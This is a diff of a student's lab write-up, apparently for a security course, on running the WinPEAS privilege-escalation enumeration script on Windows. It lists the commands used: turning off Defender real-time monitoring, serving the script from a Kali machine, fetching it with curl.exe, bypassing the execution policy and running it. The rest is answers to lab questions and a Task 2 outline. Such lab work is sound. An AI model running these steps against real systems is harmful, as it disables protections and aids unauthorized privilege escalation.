@@ -1,21 +1,45 @@
 ## Task 1
 **Screenshot of WinPEAS banner and initial execution**<br>
+<img width="718" height="438" alt="{2BCED74F-F370-4100-B2A0-FD9A7BB89648}" src="https://github.com/user-attachments/assets/3b225e17-d423-42fc-9dbc-c95ccd7df0c5" /><br>
 **Screenshot of the color-coded output summary**<br>
+<img width="454" height="88" alt="{29D8F903-5EF7-4A89-82B6-D1E4C5053597}" src="https://github.com/user-attachments/assets/e3e0843f-7039-4285-bf3d-ab956fa6aa28" /><br>
 **Output file saved as winpeas_output_[yourname].txt**<br>
-**Document the command(s) used to run WinPEAS in your Tech Journal**<br>
+<img width="741" height="152" alt="{2992123A-DD69-4C27-942A-DC765E67A52D}" src="https://github.com/user-attachments/assets/da73b336-d9c9-42c1-8748-fb8825dfd456" />
 
-Questions to Answer:<br>
+**Document the command(s) used to run WinPEAS in your Tech Journal**<br>
+I could not download winPEAS.ps1 on windows because it kept flagging it as a virus so I used my kali machine to download it instead.<br>
+To get it to my windows machine I opened a connection on port 8000 and curled it from my windows machine.<br>
+**Commands:**<br>
+ON KALI:
+* python3 -m http.server 8000 (starts a connection)<br> 
+
+ON WIN: 
+* Set-MpPreference -DisableRealtimeMonitoring $true (allows winPEAS.ps1 to download)<br>
+* curl.exe http://10.0.17.39:8000/winPEAS.ps1 -o winPEAS.ps1 (connects and downloads winPEAS.ps1)<br>
+* Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser<br>
+* .\winPEAS.ps1 | Tee-Object -FilePath winpeas_output_[name].txt
+
+### Questions to Answer:<br>
 **What hash algorithm does WinPEAS use for verification? What is the file hash?**<br>
-Algorithm: SHA256<br>
-File hash: 20122bf2bb2ec53bf6d5b83d55bc8aad23eeda3c78c8223be3805566aea5cb42
+* Algorithm: SHA256<br>
+* File hash: 20122bf2bb2ec53bf6d5b83d55bc8aad23eeda3c78c8223be3805566aea5cb42<br>
+
 **What does the RED/YELLOW/GREEN color coding indicate?**<br>
+* RED: Special privileges or a misconfiguration
+* YELLOW: Links
+* GREEN: Protection is enabled
+
 **How long did the full scan take? What factors affect scan duration?**<br>
+About 2 minutes, it would be affected by amount of files and permissions.<br>
 
 **Notes:**<br>
 General info:<br>
 Kali IP: 10.0.17.39<br>
 Windows IP: 10.0.17.56<br>
 
-I could not download winPEAS.ps1 on windows because it kept flagging it as a virus so I used my kali machine to download it instead.<br>
-
-
+## Task 2
+1. Document the bypass method.
+2. Document the 10 vulnerabilities to explain how it elevates privileges. This should explain what specific weakness is being exploited.
+3. Provide links to  resources that show how to exploit the vulnerabilities.
+4. Write a short summary on how to exploit each vulnerability.
+5. Write a short summary on how to fix each vulnerability.
